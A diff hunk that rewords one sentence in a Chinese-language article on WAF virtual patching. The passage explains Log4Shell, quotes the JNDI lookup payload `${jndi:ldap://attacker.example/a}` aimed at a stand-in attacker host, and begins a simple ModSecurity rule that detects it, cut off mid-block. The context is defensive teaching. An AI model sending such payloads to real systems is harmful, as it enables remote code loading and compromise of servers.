@@ -158,7 +158,7 @@ CRS 的文件建議了一種變化：從一開始就進行阻擋，但使用非�
 
 漏洞公布之後，在應用程式中修正它可能要花好幾天：找出每一個受影響的服務、升級、測試、部署。虛擬修補 (virtual patching) 是一條 WAF 規則，專門擋下利用該漏洞的請求，讓應用程式在真正的修正上線之前，先受到保護。
 
-2021 年 12 月的 Log4Shell 是最經典的例子。攻擊方式是把像 `${jndi:ldap://attacker.example/a}` 這樣的字串，送到任何 Log4j 可能會記錄的地方，最常見的是 User-Agent 標頭。WAF 廠商在幾小時內就推出了規則。一條過於簡單的規則長這樣：
+2021 年 12 月的 Log4Shell 是最經典的例子。攻擊方式是把像 `${jndi:ldap://attacker.example/a}` 這樣的字串，送到任何 Log4j 可能會記錄的地方，常常是 User-Agent 標頭。WAF 廠商在幾小時內就推出了規則。一條過於簡單的規則長這樣：
 
 ```text
 SecRule REQUEST_HEADERS "@contains ${jndi:" \
